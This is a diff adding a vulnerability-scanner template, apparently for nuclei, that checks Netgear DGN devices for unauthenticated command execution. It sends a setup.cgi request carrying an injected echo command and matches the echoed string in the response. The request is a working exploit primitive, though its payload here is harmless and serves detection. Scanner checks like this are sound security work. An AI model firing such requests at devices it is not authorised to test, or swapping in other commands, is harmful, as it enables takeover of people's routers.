@@ -1,0 +1,33 @@
+id: netgear-dgn-rce
+name: Netgear DGN Devices - Command Execution
+author: 3th1c_yuk1
+severity: critical
+description: This template checks for unauthenticated command execution vulnerability in Netgear DGN devices. Attackers can bypass authentication mechanisms and execute arbitrary commands with root privileges.
+tags:
+- rce
+- netgear
+- dgn
+- vuln
+- nuclei
+references:
+- https://www.crowdsec.net/blog/netgear-rce-and-how-vulnerabilities-persist-in-the-wild
+- https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/exploit/linux/http/netgear_dgn1000_setup_unauth_exec.md
+info:
+  imported-from: nuclei
+variables:
+  randstr: z4sC7sn9Xr2tggCK
+requests:
+- method: GET
+  path:
+  - /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=echo%20z4sC7sn9Xr2tggCK&curpath=/&currentsetting.htm=1
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body, 'z4sC7sn9Xr2tggCK')
+    - '!contains(body, ''echo z4sC7sn9Xr2tggCK'')'
+    - '!contains(body, ''echo%20z4sC7sn9Xr2tggCK'')'
+    - contains(content_type, 'text/plain')
+    - status_code== 200
